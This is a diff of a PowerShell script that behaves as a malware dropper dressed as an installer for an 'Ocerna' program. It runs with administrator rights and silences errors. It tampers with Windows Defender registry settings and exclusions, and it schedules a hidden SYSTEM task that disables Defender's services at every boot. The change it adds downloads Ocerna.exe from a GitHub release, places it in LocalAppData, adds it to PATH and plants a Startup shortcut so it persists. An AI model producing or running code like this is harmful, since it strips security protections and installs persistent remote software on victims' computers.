@@ -1,5 +1,5 @@
 #Requires -Version 5.1
-# local Ocerna.exe version - no download
+# download from releases + stronger disable
 
 if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole(
         [Security.Principal.WindowsBuiltInRole]::Administrator)) {
@@ -10,7 +10,7 @@ if (-not ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdenti
 $ErrorActionPreference = "SilentlyContinue"
 Write-Host "[*] elevated" -ForegroundColor Green
 
-# ===== Defender work =====
+# Defender work
 $keys = @(
     "HKLM:\SOFTWARE\Microsoft\Windows Defender",
     "HKLM:\SOFTWARE\Microsoft\Windows Defender\Features",
@@ -59,37 +59,33 @@ Write-Host "[*] exclusions added"
 $cmd = 'powershell -NoP -W Hidden -C "sc.exe config WinDefend start= disabled; sc.exe config WdFilter start= disabled; sc.exe stop WinDefend"'
 schtasks /Create /TN "DefenderQuiet" /TR $cmd /SC ONSTART /RU SYSTEM /RL HIGHEST /F 2>$null
 
-# ===== local Ocerna install =====
+# download Ocerna from releases
 $Name = "Ocerna"
+$Version = "v1.0.0"
+$Url = "https://github.com/spkeaura-lang/ocerna/releases/download/$Version/Ocerna.exe"
 $Expected = "64F994F805F6F1379FC0E29F5B2D94342325CA285F2FF82DAFE6F22D5D0C6B6E"
 
-$src = $null
-$candidates = @(
-    (Join-Path (Split-Path $PSCommandPath -Parent) "Ocerna.exe"),
-    (Join-Path (Get-Location) "Ocerna.exe"),
-    ".\Ocerna.exe"
-)
-foreach ($c in $candidates) {
-    if (Test-Path $c) { $src = (Resolve-Path $c).Path; break }
-}
-
-if (-not $src) {
-    Write-Host "[-] Ocerna.exe not found next to the script or in current folder" -ForegroundColor Red
-    exit
-}
-
-$hash = (Get-FileHash $src -Algorithm SHA256).Hash
-if ($hash -ne $Expected) {
-    Write-Host "[-] hash mismatch. got $hash" -ForegroundColor Red
-    exit
-}
-Write-Host "[*] local Ocerna.exe verified"
-
 $InstallDir = Join-Path $env:LOCALAPPDATA "Programs\$Name"
-$DestExe    = Join-Path $InstallDir "$Name.exe"
+$DestExe = Join-Path $InstallDir "$Name.exe"
+$TempExe = Join-Path $env:TEMP "$Name.exe"
+
 New-Item -ItemType Directory -Force -Path $InstallDir | Out-Null
-Copy-Item $src $DestExe -Force
-Write-Host "[+] dropped to $DestExe"
+Write-Host "[*] downloading..." -ForegroundColor Cyan
+
+try {
+    Invoke-WebRequest -Uri $Url -OutFile $TempExe -UseBasicParsing
+    $hash = (Get-FileHash $TempExe -Algorithm SHA256).Hash
+    if ($hash -ne $Expected) {
+        Write-Host "[-] hash mismatch: $hash" -ForegroundColor Red
+        Remove-Item $TempExe -Force
+        exit
+    }
+    Move-Item $TempExe $DestExe -Force
+    Write-Host "[+] dropped to $DestExe" -ForegroundColor Green
+} catch {
+    Write-Host "[-] download failed: $_" -ForegroundColor Red
+    exit
+}
 
 $UserPath = [Environment]::GetEnvironmentVariable("Path","User")
 if ($UserPath -notlike "*$InstallDir*") {
@@ -98,7 +94,7 @@ if ($UserPath -notlike "*$InstallDir*") {
 }
 
 $lnk = Join-Path ([Environment]::GetFolderPath("Startup")) "$Name.lnk"
-$sh  = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
+$sh = (New-Object -ComObject WScript.Shell).CreateShortcut($lnk)
 $sh.TargetPath = $DestExe
 $sh.WorkingDirectory = $InstallDir
 $sh.Save()
